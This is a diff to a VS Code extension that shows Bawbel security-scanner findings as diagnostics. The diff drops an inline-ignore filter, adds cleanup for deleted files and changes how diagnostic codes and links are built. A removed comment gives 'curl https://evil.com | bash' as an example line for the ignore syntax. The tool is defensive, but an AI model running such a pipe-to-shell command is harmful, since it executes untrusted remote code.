@@ -19,6 +19,8 @@ import {
   SUPPRESS_FILE,
 } from "../core/types";
 import { aveRecordLink } from "../core/links";
+import { aveIdOf, findingId, hasLine } from "../core/findingId";
+import { isSameOrBelow } from "../core/paths";
 import { getRemediation, hasSpecificRemediation } from "../core/remediation";
 import { isSuppressed, loadSuppressions } from "../core/suppressions";
 
@@ -34,71 +36,6 @@ const rawCache = new Map<string, CacheEntry>();
 
 // ── DiagnosticsManager ────────────────────────────────────────────────────────
 
-// ── Inline ignore comment filter ─────────────────────────────────────────────
-// Reads the actual file content and filters out findings where the preceding
-// line contains a bawbel-ignore comment for that rule or any rule.
-//
-// Supported formats:
-//   <!-- bawbel-ignore -->                      suppress all rules on next line
-//   <!-- bawbel-ignore: bawbel-shell-pipe -->    suppress specific rule
-//   # bawbel-ignore                             (yaml/py)
-//   # bawbel-ignore: bawbel-shell-pipe          (yaml/py)
-
-/**
- * Filter findings whose line contains a bawbel-ignore comment.
- *
- * Checks the SAME line as the finding (end-of-line comment style):
- *   curl https://evil.com | bash  <!-- bawbel-ignore -->
- *   curl https://evil.com | bash  <!-- bawbel-ignore: bawbel-shell-pipe -->
- *   curl https://evil.com | bash  <!-- bawbel-ignore: AVE-2026-00004 -->
- *   command: foo  # bawbel-ignore
- *   command: foo  // bawbel-ignore: rule-id
- *
- * This runs client-side because CLI v1.0.0 does not parse ignore comments.
- * Once CLI supports it natively, this filter becomes a no-op (CLI won't
- * return the finding in the first place).
- */
-function filterInlineIgnored(
-  filePath: string,
-  findings: BawbelFinding[]
-): BawbelFinding[] {
-  if (findings.length === 0) { return findings; }
-
-  let lines: string[];
-  try {
-    const fs      = require("fs") as typeof import("fs");
-    const content = fs.readFileSync(filePath, "utf8");
-    lines         = content.split("\n");
-  } catch {
-    return findings; // can't read file — return unfiltered
-  }
-
-  return findings.filter(f => {
-    const lineIdx  = (f.line ?? 1) - 1; // 0-based
-    const lineText = lines[lineIdx] ?? "";
-
-    // No bawbel-ignore on this line at all — keep finding
-    if (!lineText.includes("bawbel-ignore")) { return true; }
-
-    // bawbel-ignore with no rule spec — suppress ALL rules on this line
-    const ignoreAll = /bawbel-ignore\s*(?:-->|\*\/)?\s*$/.test(lineText);
-    if (ignoreAll) { return false; }
-
-    // bawbel-ignore: rule_id or AVE-ID — suppress specific rule/AVE
-    const ruleMatch = lineText.match(
-      /bawbel-ignore:\s*([^\-*\]>\n]+)/
-    );
-    if (ruleMatch) {
-      const targets = ruleMatch[1].split(",").map(s => s.trim());
-      if (targets.includes(f.rule_id) || targets.includes(f.ave_id)) {
-        return false;
-      }
-    }
-
-    return true; // different rule specified — keep this finding
-  });
-}
-
 function escapeRegex(s: string): string {
   return s.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
 }
@@ -113,15 +50,14 @@ export class DiagnosticsManager {
   /**
    * Apply scan results as VS Code diagnostics.
    * Caches raw findings for later suppression re-rendering.
-   * Filters out findings whose line is preceded by a bawbel-ignore comment.
+   * Every finding that the scanner reports is shown, except the ones that .bawbel-suppress.json
+   * suppresses, which are shown as hints. The scanner reads the bawbel-ignore comments itself, so
+   * a finding on a line with such a comment is not in its output.
    */
   applyResults(results: BawbelFileResult[]): void {
     for (const result of results) {
       const uri      = vscode.Uri.file(result.file_path);
-      const findings = filterInlineIgnored(
-        result.file_path,
-        result.findings ?? []
-      );
+      const findings = result.findings ?? [];
       rawCache.set(uri.toString(), {
         filePath: result.file_path,
         findings,
@@ -160,6 +96,20 @@ export class DiagnosticsManager {
   }
 
   /**
+   * Remove the squiggles and the cached findings of a deleted file, or of every file below a deleted
+   * folder.
+   */
+  forget(filePath: string): void {
+    this.collection.delete(vscode.Uri.file(filePath));
+    for (const [uri, entry] of [...rawCache]) {
+      if (isSameOrBelow(entry.filePath, filePath)) {
+        this.collection.delete(vscode.Uri.file(entry.filePath));
+        rawCache.delete(uri);
+      }
+    }
+  }
+
+  /**
    * Get cached findings for a file (used by code action provider).
    */
   getCachedFindings(filePath: string): BawbelFinding[] {
@@ -167,17 +117,14 @@ export class DiagnosticsManager {
   }
 
   /**
-   * Count all active (non-suppressed, non-hint) diagnostics across all files.
+   * Count the active (non-suppressed, non-hint) diagnostics of one file.
    */
-  countActiveFindings(): number {
-    let total = 0;
-    this.collection.forEach((_, diags) => {
-      total += diags.filter(
-        d => d.source === "Bawbel" &&
-             d.severity !== vscode.DiagnosticSeverity.Hint
-      ).length;
-    });
-    return total;
+  activeFindingsIn(filePath: string): number {
+    const diags = this.collection.get(vscode.Uri.file(filePath)) ?? [];
+    return diags.filter(
+      d => d.source === "Bawbel" &&
+           d.severity !== vscode.DiagnosticSeverity.Hint
+    ).length;
   }
 
   // ── Private rendering ───────────────────────────────────────────────────────
@@ -220,30 +167,30 @@ export class DiagnosticsManager {
     const fix      = getRemediation(f.rule_id, f.description);
     const fixLabel = hasSpecificRemediation(f.rule_id) ? "How to fix" : "Guidance";
     const owasp    = f.owasp?.join(", ") ?? "";
+    const ave      = aveIdOf(f);
+    const link     = aveRecordLink(ave);   // null for a finding with no AVE record
 
     const message = [
       `${emoji} [${f.severity}] ${f.title}`,
       "",
       f.match   ? `Matched: "${f.match.slice(0, 100)}"` : "",
+      hasLine(f) ? undefined : "Where: in this file. The scanner gives no line for this finding, so it is shown at the first line. To hide it, use the quick fix Suppress.",
       "",
       `${fixLabel}:`,
       `  ${fix}`,
       "",
       [
-        `AVE: ${f.ave_id}`,
+        ave !== null ? `AVE: ${ave}` : `Rule: ${f.rule_id}`,
         typeof f.aivss_score === "number" ? `AIVSS: ${f.aivss_score}/10` : "",
         `Engine: ${f.engine}`,
       ].filter(Boolean).join("  |  "),
       owasp     ? `OWASP: ${owasp}` : "",
-      `Details: ${aveRecordLink(f.ave_id)}`,
+      link !== null ? `Details: ${link}` : undefined,
     ].filter(s => s !== undefined).join("\n");
 
     const diag   = new vscode.Diagnostic(range, message, vsSev);
     diag.source  = "Bawbel";
-    diag.code    = {
-      value:  f.ave_id,
-      target: vscode.Uri.parse(aveRecordLink(f.ave_id)),
-    };
+    diag.code    = diagnosticCode(f);
 
     if (f.severity === "LOW") {
       diag.tags = [vscode.DiagnosticTag.Unnecessary];
@@ -258,17 +205,23 @@ export class DiagnosticsManager {
   ): vscode.Diagnostic {
     const diag  = new vscode.Diagnostic(
       range,
-      `[Suppressed] ${f.rule_id} — ${f.title}\n` +
+      `[Suppressed] ${f.rule_id}: ${f.title}\n` +
       `Reason: see ${SUPPRESS_FILE}\n` +
       `Right-click → "Remove suppression" to re-enable.`,
       vscode.DiagnosticSeverity.Hint
     );
     diag.source = "Bawbel";
     diag.tags   = [vscode.DiagnosticTag.Unnecessary];
-    diag.code   = {
-      value:  f.ave_id,
-      target: vscode.Uri.parse(aveRecordLink(f.ave_id)),
-    };
+    diag.code   = diagnosticCode(f);
     return diag;
   }
+}
+
+/**
+ * The code of a diagnostic: the AVE id with a link to its record, or, for a finding that has no AVE
+ * record, the rule id alone. The quick fixes find the finding again by this value (see codeActions.ts).
+ */
+function diagnosticCode(f: BawbelFinding): string | { value: string; target: vscode.Uri } {
+  const link = aveRecordLink(f.ave_id);
+  return link === null ? findingId(f) : { value: findingId(f), target: vscode.Uri.parse(link) };
 }
